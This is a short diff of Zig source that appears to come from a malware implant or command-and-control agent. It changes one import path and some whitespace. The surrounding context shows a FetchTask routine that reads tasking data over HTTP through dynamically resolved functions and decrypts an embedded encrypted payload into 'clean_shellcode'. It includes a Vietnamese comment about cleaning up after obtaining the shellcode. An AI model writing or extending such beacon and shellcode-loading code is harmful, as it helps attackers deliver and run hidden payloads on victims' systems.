@@ -1,6 +1,6 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const resolver = @import("../api/resolver.zig");
+const resolver = @import("../resolver.zig");
 const defs = @import("../definitions/definitions.zig");
 const tasking = @import("../core/tasking.zig");
 const storage = @import("../storage/crypto.zig");
@@ -104,7 +104,7 @@ pub fn FetchTask(allocator: std.mem.Allocator) !?tasking.TaskPacket {
     while (pQueryData(hRequest, &dwSize) != 0 and dwSize > 0) {
         const buffer = try allocator.alloc(u8, dwSize);
         defer allocator.free(buffer);
-        
+
         var dwDownloaded: u32 = 0;
         if (pReadData(hRequest, @ptrCast(buffer.ptr), dwSize, &dwDownloaded) != 0) {
             try response_data.appendSlice(allocator, buffer[0..dwDownloaded]);
@@ -130,7 +130,7 @@ pub fn FetchTask(allocator: std.mem.Allocator) !?tasking.TaskPacket {
     const clean_shellcode = try allocator.alloc(u8, shellcode_len);
 
     try storage.processPayload(allocator, encrypted_payload, clean_shellcode);
-    
+
     // Cleanup full_data sau khi đã có shellcode sạch
     allocator.free(full_data);
 
